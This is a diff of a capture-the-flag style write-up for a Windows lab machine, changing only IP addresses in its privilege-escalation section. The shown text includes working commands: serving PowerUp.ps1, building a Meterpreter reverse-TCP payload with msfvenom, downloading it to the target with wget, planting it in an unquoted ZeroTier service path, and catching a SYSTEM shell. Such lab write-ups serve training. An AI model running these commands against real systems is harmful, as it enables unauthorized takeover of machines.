@@ -260,7 +260,7 @@ Figure 9: Establishing an RDP session as `bitbucket` and retrieving `user.txt` f
 
 ### Hosting and Transferring PowerUp.ps1 for Privilege Escalation Enumeration
 
-To identify potential Windows privilege escalation vectors, the `PowerUp.ps1` script from PowerSploit was located on the attacker machine and hosted via a local Python HTTP server on port `8000`. The target machine (`10.48.173.96`) then successfully fetched the script via an HTTP `GET` request.
+To identify potential Windows privilege escalation vectors, the `PowerUp.ps1` script from PowerSploit was located on the attacker machine and hosted via a local Python HTTP server on port `8000`. The target machine (`10.49.147.156`) then successfully fetched the script via an HTTP `GET` request.
 
 #### Commands Executed
 First Time Terminal
@@ -274,17 +274,17 @@ python3 -m http.server 8000
 #### 📸 Proof of Concept (PoC):
 
 ![Hosting PowerUp.ps1 via Python HTTP Server](./PoC/Screenshot_21.png)
-*Figure 10: Locating `PowerUp.ps1` and serving it over HTTP port 8000, showing successful `GET /PowerUp.ps1` requests from the target (`10.48.173.96`).*
+*Figure 10: Locating `PowerUp.ps1` and serving it over HTTP port 8000, showing successful `GET /PowerUp.ps1` requests from the target (`10.49.147.156`).*
 
 ### Generating and Hosting the Malicious Executable (`shell.exe`)
 
-To exploit the identified privilege escalation vector, a Windows reverse TCP Meterpreter executable (`shell.exe`) was generated using `msfvenom`, pointing back to the attacker machine (`192.168.132.225`) on port `4444`. A local Python HTTP server was then started on port `8002` to host and transfer the payload to the target system.
+To exploit the identified privilege escalation vector, a Windows reverse TCP Meterpreter executable (`shell.exe`) was generated using `msfvenom`, pointing back to the attacker machine (`192.168.124.142`) on port `4444`. A local Python HTTP server was then started on port `8002` to host and transfer the payload to the target system.
 
 #### Commands Executed
 
 2nd Time terminal
 ```bash
-msfvenom -p windows/meterpreter/reverse_tcp lhost=192.168.132.225 lport=4444 -f exe -o shell.exe
+msfvenom -p windows/meterpreter/reverse_tcp lhost=192.168.124.142 lport=4444 -f exe -o shell.exe
 python3 -m http.server 8002
 ```
 
@@ -303,7 +303,7 @@ After transferring `PowerUp.ps1` to the target (`C:\Users\bitbucket`), the modul
 First Time powershell
 ```bash
 whoami
-wget '192.168.132.225:8000/PowerUp.ps1' -o PowerUp.ps1
+wget '192.168.124.142:8000/PowerUp.ps1' -o PowerUp.ps1
 Import-Module .\PowerUp.ps1
 Get-UnquotedService
 ```
@@ -323,7 +323,7 @@ Navigating into the writable directory `C:\Program Files (x86)\Zero Tier`, the m
 2nd Time Powershell
 ```bash
 cd "C:\Program Files (x86)\Zero Tier"
-wget "192.168.132.225:8002/shell.exe" -o Zero.exe
+wget "192.168.124.142:8002/shell.exe" -o Zero.exe
 Stop-Service -name zerotieroneservice
 Start-Service -name zerotieroneservice
 ```
@@ -342,13 +342,13 @@ First, launch `msfconsole` and configure `multi/handler` with the `windows/meter
 ```bash
 msfconsole -q
 use multi/handler
-set lhost 192.168.132.225
+set lhost 192.168.124.142
 set payload windows/meterpreter/reverse_tcp
 run
 ```
 
 ### 2. Receiving the Session & Checking Privileges
-A reverse Meterpreter session was received from the target machine (`10.48.167.61`). Although the initial session died unexpectedly, restarting the handler established a new session (`session 2`) with `NT AUTHORITY\SYSTEM` privileges:
+A reverse Meterpreter session was received from the target machine (`10.49.147.156`). Although the initial session died unexpectedly, restarting the handler established a new session (`session 2`) with `NT AUTHORITY\SYSTEM` privileges:
 
 ```text
 meterpreter > getuid
